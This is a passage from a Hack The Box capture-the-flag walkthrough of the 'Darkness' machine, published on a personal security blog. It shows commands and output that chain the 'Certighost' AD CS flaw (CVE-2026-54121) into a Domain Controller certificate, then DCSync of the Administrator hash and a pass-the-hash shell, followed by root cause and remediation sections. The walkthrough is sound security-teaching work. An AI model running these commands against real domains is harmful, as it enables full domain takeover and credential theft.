+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">Certificate Authorities: DARKNESS-CA
+  Web Enrollment: HTTP Disabled, HTTPS Disabled
+  User Specified SAN: Disabled
+  Access Rights: Enroll — DARKNESS.HTB\Authenticated Users
+Certificate Templates: Machine (Display Name: Computer)
+  Enabled: True, Client Authentication: True
+  Enrollee Supplies Subject: False
+  Certificate Name Flag: SubjectAltRequireDns, SubjectRequireDnsAsCn
+  Enrollment Rights: Domain Admins, Domain Computers, Enterprise Admins
+</code></pre>
+<ul>
+<li>No obvious ESC1/ESC2/ESC3/ESC6/ESC7/ESC8 (web enrollment is down, no SAN override, no ManageCA rights). But the <code>Machine</code> template requires the CA to look up the requester's DNS identity from AD rather than letting the requester specify it — and separately, the CA had <code>EDITF_ENABLECHASECLIENTDC</code> (flag value <code>0x100000</code>) enabled, meaning it would follow a client-supplied &quot;chase DC&quot; (CDC) hint when resolving that identity.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong>
+With no ACL path and no classic ESCx template flaw, the <code>EDITF_ENABLECHASECLIENTDC</code> flag stood out as the real lead — it's exactly the condition exploited by <strong>CVE-2026-54121 (&quot;Certighost&quot;)</strong>.</p>
+<h4>Step 6 — Privilege Escalation via CVE-2026-54121 (&quot;Certighost&quot;)</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Escalate to Administrator using the AD CS misconfiguration found above.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<p><strong>CVE-2026-54121 (&quot;Certighost&quot;)</strong>, discovered by Aniq Fakhrul (@aniqfakhrul) and Muhammad Ali (@h0j3n), is a CVSS 8.8 improper-authorization flaw (CWE-285) in AD CS, patched by Microsoft on July 14, 2026. It lets any authenticated low-privileged domain user manipulate attributes on a machine account they control (enabled by the default <code>ms-DS-MachineAccountQuota</code>) to request a certificate that impersonates a Domain Controller.</p>
+<blockquote>
+<p>In plain terms: the CA needed to verify &quot;who is really asking for this certificate,&quot; and it was willing to ask a remote server the attacker controls for the answer — then believe whatever that server said. The attacker stands up a fake SMB/LDAP server, tells the CA &quot;this request is definitely from DC01,&quot; and the CA issues a Domain Controller certificate on the spot.</p>
+</blockquote>
+<pre><code class="language-bash">$ sudo nc -lvnp 445
+$ sudo nc -lvnp 389
+</code></pre>
+<pre><code class="language-powershell">Test-NetConnection 10.10.14.89 -Port 445
+Test-NetConnection 10.10.14.89 -Port 389
+</code></pre>
+<ul>
+<li>Confirmed the attacker box could receive inbound connections from the DC on the ports the rogue SMB/LDAP servers would need.</li>
+</ul>
+<pre><code class="language-bash">$ git clone https://github.com/aniqfakhrul/CVE-2026-54121 &amp;&amp; cd CVE-2026-54121
+</code></pre>
+<ul>
+<li>Public PoC for Certighost, named <code>certighost.py</code>.</li>
+</ul>
+<pre><code class="language-bash">$ sudo python3 certighost.py \
+  -d darkness.htb -u l.dustiness -p '&lt;REDACTED&gt;' \
+  --dc-ip 10.129.9.103 --ca DARKNESS-CA --ca-ip 10.129.9.103 \
+  --listener 10.10.14.89 --target-san 'DC01$' --template Machine --debug
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">[*] Creating computer: GHOSTDTGXSFQZ$
+[*] Starting rogue servers (LSA:445 + LDAP:389)
+[*] Requesting certificate (template=Machine, cdc=10.10.14.89)
+[DEBUG] Rogue SMB NetLogon: validating DARKNESS\DC01$ — NTSTATUS 0x00000000 (STATUS_SUCCESS)
+[DEBUG] CA RPC: request_id=11, disposition=3 (CR_DISP_ISSUED)
+    Saved: dc01.pfx
+[*] PKINIT as DC01$
+[*] Got hash for DC01$:
+    DC01$:aad3b435b51404eeaad3b435b51404ee:&lt;NT_DC01&gt;
+    ccache: dc01.ccache
+[*] GGWP
+</code></pre>
+<ul>
+<li>The CA issued a valid certificate for <code>DC01$</code> to a rogue computer account (<code>GHOSTDTGXSFQZ$</code>), proving the requester's real identity never mattered once the CA trusted the forged DNS lookup. PKINIT authentication with that certificate yielded the DC's own NT hash.</li>
+</ul>
+<pre><code class="language-bash">$ secretsdump.py -hashes :&lt;NT_DC01&gt; 'darkness.htb/DC01$@10.129.9.103' -just-dc-user Administrator
+</code></pre>
+<ul>
+<li><code>DC01$</code> has <code>DS-Replication-Get-Changes-All</code> rights by default (every DC does), so its hash is enough to DCSync any account — including Administrator.</li>
+</ul>
+<pre><code class="language-text">[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+Administrator:500:&lt;redacted&gt;:&lt;redacted&gt;:::
+</code></pre>
+<pre><code class="language-bash">$ evil-winrm -i 10.129.9.103 -u Administrator -H &lt;NT_ADMIN&gt;
+</code></pre>
+<ul>
+<li>Pass-the-Hash straight into an Administrator shell — no cracking needed.</li>
+</ul>
+<pre><code class="language-text">*Evil-WinRM* PS C:\Users\Administrator&gt; whoami
+darkness\administrator
+*Evil-WinRM* PS C:\Users\Administrator\Desktop&gt; type root.txt
+&lt;redacted&gt;
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong>
+By exploiting Certighost's trust in a forged DNS &quot;chase&quot; lookup, a low-privileged domain account was turned into a valid Domain Controller certificate, which converted directly into the Domain Controller's own NT hash. From there, DCSync and Pass-the-Hash are textbook moves: one abuses a legitimate AD replication feature, the other skips password cracking entirely. Box owned.</p>
+<h3>Exploit / Solver Script (full chain summary)</h3>
+<pre><code class="language-text">1. Enumerate services (nmap), identify AD DS + IIS, add vhosts to /etc/hosts.
+2. Exhaust generic wordlists on darkness.htb, pivot to a DevOps/CI-themed
+   subdomain guess, and find devops-portal -&gt; TeamCity 2026.1.2.
+3. Exploit CVE-2026-63077 (TeamCity unauth RCE) for a foothold as svc_teamcity,
+   then stabilize the shell.
+4. Read TeamCity's config files, recover and decrypt the scrambled VCS Root
+   password (default 3DES key), and reuse it to log in as l.dustiness (user.txt).
+5. Run BloodHound (no ACL path found) and Certipy (finds the Machine template +
+   EDITF_ENABLECHASECLIENTDC flag on DARKNESS-CA).
+6. Exploit CVE-2026-54121 (&quot;Certighost&quot;) to get a DC01$ certificate, PKINIT to
+   its NT hash, DCSync the Administrator hash, and Pass-the-Hash in (root.txt).
+</code></pre>
+<h2>5. Failed Attempts &amp; Lessons Learned</h2>
+<table>
+<thead>
+<tr>
+<th>Attempt</th>
+<th>Why it failed</th>
+<th>Lesson</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Directory brute-force on <code>darkness.htb</code> with <code>common.txt</code> and <code>raft-medium-words</code></td>
+<td>The site is a static marketing page — nothing dynamic to find</td>
+<td>Confirm whether the target is even likely to have hidden endpoints before escalating wordlist size</td>
+</tr>
+<tr>
+<td>Subdomain fuzzing with standard top-1M wordlists (5K/20K/110K)</td>
+<td>None of those lists prioritize hyphenated, organization-specific names like <code>devops-portal</code></td>
+<td>Read the target's own context clues (marketing copy, tech stack hints) to build a small, targeted wordlist instead of just scaling up a generic one</td>
+</tr>
+<tr>
+<td>Enumerating Kerberos/LDAP/SMB directly while the web path was still unclear</td>
+<td>Pure rabbit hole — nothing actionable came out of it</td>
+<td>Don't abandon a promising lead (the web service) for unrelated services just because progress feels slow</td>
+</tr>
+<tr>
+<td>BloodHound ACL analysis from <code>l.dustiness</code></td>
+<td>No outbound ACL edges to Administrator or Domain Admins exist in this environment</td>
+<td>An empty ACL graph only rules out <em>ACL-based</em> privesc — always check AD CS separately with Certipy</td>
+</tr>
+</tbody>
+</table>
+<h2>6. Root Cause</h2>
+<p>Two separate weaknesses chained together to produce full domain compromise:</p>
+<ol>
+<li><strong>TeamCity on <code>devops-portal</code> was unpatched and internet-facing</strong>, exposing CVE-2026-63077 (unauthenticated RCE via the build-agent polling protocol), and its VCS Root credentials were stored with TeamCity's default &quot;scrambling&quot; (a fixed, publicly known 3DES key) instead of a custom encryption key — so anyone with filesystem access to the TeamCity server could recover real plaintext secrets.</li>
+<li><strong>That recovered password was reused</strong> by the real user <code>l.dustiness</code> for their domain/WinRM login, turning a service-account compromise into a genuine foothold.</li>
+<li><strong>The Certificate Authority <code>DARKNESS-CA</code> had <code>EDITF_ENABLECHASECLIENTDC</code> enabled</strong>, letting it trust a client-supplied &quot;chase DC&quot; hint when resolving the requester's identity for the <code>Machine</code> certificate template — the exact flaw behind CVE-2026-54121 (&quot;Certighost&quot;) — allowing any authenticated domain user to obtain a certificate impersonating <code>DC01$</code> and pivot that into DCSync.</li>
+</ol>
+<p><strong>Real-world parallel:</strong> Both CVEs here are real, patched 2026 vulnerabilities — CVE-2026-63077 was patched by JetBrains in TeamCity 2025.11.7/2026.1.3, and CVE-2026-54121 (&quot;Certighost&quot;) was patched by Microsoft's July 2026 security updates after being reported by Aniq Fakhrul and Muhammad Ali. The pattern of &quot;exposed internal DevOps tool → credential harvesting → password reuse → AD CS misconfiguration → DCSync&quot; mirrors a huge number of real-world breach post-mortems; none of the individual steps here are exotic, which is exactly why the chain is worth understanding end to end.</p>
+<h2>7. How to Prevent It (Defense Perspective)</h2>
+<h3>Remediation Recommendations</h3>
+<table>
+<thead>
+<tr>
+<th>Priority</th>
+<th>Fix</th>
+<th>Type</th>
+<th>Effort</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>[CRITICAL] Immediate</td>
+<td>Patch TeamCity to 2025.11.7 / 2026.1.3 or later (fixes CVE-2026-63077); don't expose the build-agent polling endpoint to the public internet</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>[CRITICAL] Immediate</td>
+<td>Apply Microsoft's July 2026 security update to every CA server (fixes CVE-2026-54121 / Certighost)</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>[HIGH] Short-term</td>
+<td>Configure a custom TeamCity encryption key (<code>config/encryption-config.xml</code>) instead of relying on the default scrambling scheme for VCS/secret parameters</td>
+<td>Mitigation</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>[HIGH] Short-term</td>
+<td>Enforce unique passwords between service accounts and real domain users — no reuse, ever</td>
+<td>Hardening</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>[MEDIUM] Long-term</td>
+<td>Periodically audit AD CS with Certipy/PingCastle for dangerous <code>EditFlags</code>, template misconfigurations, and excessive enrollment rights</td>
+<td>Process</td>
+<td>Medium</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Example hardening command (disable the vulnerable CA flag going forward):</strong></p>
+<pre><code class="language-powershell"># Clear EDITF_ENABLECHASECLIENTDC from the CA policy module, then restart the service
+certutil -setreg policy\EditFlags -EDITF_ENABLECHASECLIENTDC
+net stop certsvc &amp;&amp; net start certsvc
+</code></pre>
+<p><em>(Treat this as a general hardening pointer, not an official vendor patch command — always validate against Microsoft's own advisory for your CA's exact configuration before changing production settings.)</em></p>
+<h2>8. Key Takeaways</h2>
+<ul>
+<li>✅ When generic wordlists dry up, use the target's own context (marketing copy, visible tech stack) to guess organization-specific naming — it beats brute-forcing blindly.</li>
+<li>✅ TeamCity's default &quot;scrambled&quot; secrets are reversible 3DES, not real encryption — always set a custom key for anything handling real credentials.</li>
+<li>✅ Password reuse between a service account and a real domain user is still one of the fastest lateral-movement tricks in the book.</li>
+<li>✅ A clean BloodHound ACL graph doesn't mean there's no privesc path — AD CS is its own attack surface and deserves a dedicated look with Certipy.</li>
+<li>✅ <code>EDITF_ENABLECHASECLIENTDC</code> plus a template that makes the CA infer the requester's DNS identity is a direct line to Domain Controller impersonation (CVE-2026-54121).</li>
+</ul>
+<h2>9. Short Timeline</h2>
+<table>
+<thead>
+<tr>
+<th>Date</th>
+<th>Activity</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2026-12-12</td>
+<td>Initial nmap sweep against the target; AD DS + web service confirmed</td>
+</tr>
+<tr>
+<td>2026-12-18</td>
+<td>Resumed on a fresh instance IP; full service scan, discovered <code>devops-portal</code> (TeamCity 2026.1.2), exploited CVE-2026-63077 for a foothold as <code>svc_teamcity</code></td>
+</tr>
+<tr>
+<td>2026-12-19</td>
+<td>Decrypted TeamCity VCS credentials, reused them to reach <code>l.dustiness</code> via WinRM (user.txt); enumerated AD CS with Certipy; exploited CVE-2026-54121 (&quot;Certighost&quot;) to impersonate <code>DC01$</code>, DCSync'd Administrator, and obtained root.txt</td>
+</tr>
+</tbody>
+</table>
+<h2>References</h2>
+<ol>
+<li>NVD. <em>CVE-2026-63077 Detail</em>. 2026. https://nvd.nist.gov/vuln/detail/CVE-2026-63077 — accessed 2026-12-19</li>
+<li>JetBrains. <em>Critical Security Issue Affecting TeamCity On-Premises (CVE-2026-63077)</em>. 2026. https://blog.jetbrains.com/teamcity/2026/07/cve-2026-63077/ — accessed 2026-12-19</li>
+<li>JetBrains. <em>TeamCity Security Notes — secure value scrambling and custom encryption keys</em>. https://www.jetbrains.com/help/teamcity/security-notes.html — accessed 2026-12-19</li>
+<li>Microsoft Defender Blog. <em>Detecting CVE-2026-54121 (Certighost) with Microsoft Defender</em>. 2026. https://techcommunity.microsoft.com/blog/microsoftthreatprotectionblog/detecting-cve-2026-54121-certighost-with-microsoft-defender/4542861 — accessed 2026-12-19</li>
+<li>The Hacker News. <em>Certighost Exploit Lets Low-Privileged Active Directory Users Impersonate a Domain Controller</em>. 2026. https://thehackernews.com/2026/07/certighost-exploit-lets-low-privileged.html — accessed 2026-12-19</li>
+<li>sfewer-r7. <em>CVE-2026-63077 PoC (TeamCity unauthenticated RCE)</em>. GitHub. https://github.com/sfewer-r7/CVE-2026-63077</li>
+<li>aniqfakhrul / h0j3n. <em>CVE-2026-54121 — Certighost PoC</em>. GitHub. https://github.com/aniqfakhrul/CVE-2026-54121</li>
+<li>CWE/MITRE ATT&amp;CK terms referenced: CWE-502 (Deserialization of Untrusted Data), CWE-285 (Improper Authorization), T1190 (Exploit Public-Facing Application), T1552 (Unsecured Credentials), T1558 (Steal or Forge Kerberos Tickets), T1003.006 (OS Credential Dumping: DCSync), T1550.002 (Pass the Hash)</li>
+</ol>
+
+        </article>
+    </main>
+
+    <!-- SIDEBAR KANAN UNTUK STRIP TOC -->
+    <aside class="toc-sidebar" aria-label="Table of Contents">
+        <div class="toc-wrapper">
+            <nav id="toc-nav" class="toc-nav">
+                <!-- JavaScript akan otomatis men-generate strip berdasarkan tag H2 -->
+            </nav>
+        </div>
+    </aside>
+</div>
+
+<section class="share-section" aria-labelledby="share-title">
+    <h2 id="share-title"><i class="fas fa-share-alt" aria-hidden="true"></i> Share This Write-up</h2>
+    <p>Found an interesting vulnerability or want to discuss it? Share this article with other security professionals:</p>
+    <div class="share-buttons">
+        <a href="https://twitter.com/intent/tweet?text=HTB%20Machine%3A%20Darkness%20%E2%80%94%20Full%20Walkthrough&url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Fdarkness_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn twitter"><i class="fab fa-x-twitter" aria-hidden="true"></i> X (Twitter)<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://www.linkedin.com/sharing/share-offsite/?url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Fdarkness_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn linkedin"><i class="fab fa-linkedin-in" aria-hidden="true"></i> LinkedIn<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://api.whatsapp.com/send?text=HTB%20Machine%3A%20Darkness%20%E2%80%94%20Full%20Walkthrough%20-%20https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Fdarkness_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn whatsapp"><i class="fab fa-whatsapp" aria-hidden="true"></i> WhatsApp<span class="sr-only"> (opens in new tab)</span></a>
+        <button type="button" class="btn share-btn copy" data-copy>
+            <i class="fas fa-link" aria-hidden="true"></i> <span class="copy-label" data-done="Copied!" aria-live="polite">Copy Link</span>
+        </button>
+    </div>
+</section>
+
+
+<aside class="related-section" aria-labelledby="related-title">
+    <h2 id="related-title"><i class="fas fa-link" aria-hidden="true"></i> Related Content</h2>
+    <div class="card-grid">
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/spindle_writeup/">HTB Machine: Spindle — Full Walkthrough</a></h3>
+        </article>
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/stream_writeup/">HTB Season 12: Stream — Full Walkthrough</a></h3>
+        </article>
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/touch_writeup/">HTB Season 12: Touch — Full Walkthrough</a></h3>
+        </article>
+        
+    </div>
+</aside>
+
+
+            </div>
+        </main>
+
+        <footer class="main-footer">
+            <p class="disclaimer"><strong class="warn">Disclaimer:</strong> All information, techniques, and Proof of Concept (PoC) on this website are intended solely for educational and security research purposes. The author is not responsible for any misuse of this information.</p>
+            <p class="copyright">&copy; 2026 Reylucha Biel / Cybersecurity Journey. All rights reserved.</p>
+        </footer>
+    </div>
+</body>
+</html>
